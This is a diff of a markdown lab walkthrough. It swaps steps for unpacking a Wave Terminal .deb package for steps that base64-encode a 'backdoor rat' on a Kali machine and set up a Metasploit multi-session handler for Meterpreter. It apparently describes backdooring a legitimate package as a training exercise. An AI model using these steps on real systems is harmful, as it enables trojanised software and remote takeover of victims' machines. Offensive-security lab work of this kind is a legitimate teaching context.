@@ -112,14 +112,20 @@ Specifically look for the `.deb`
 
 ### Once it is downloaded then you can unpack it and open its directory 
 
+On out Kali box champuser@kali base encode the backdoor rat 
 ```
-dpkg-deb -R waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5
-cd waveterm-linux-amd64-0.14.5
-cd DEBIAN/
-ls
+cd ~
+base64 backdoor > y.b
+ls -l y.b
 ```
-<img width="771" height="130" alt="image" src="https://github.com/user-attachments/assets/b9cbc3a8-f772-4d9a-862e-10f48ec2175f" />
-<img width="685" height="267" alt="image" src="https://github.com/user-attachments/assets/a2cdf5a9-78bd-4d52-af77-aa1522ee09c5" />
+<img width="611" height="77" alt="image" src="https://github.com/user-attachments/assets/6893db2b-8ea2-420f-a61f-fd36de2c657f" />
 
+
+Then on our Meterpreter session started via out champuser@kali box 
+```
+background
+set ExitOnSession false
+run -j
+```
 
 
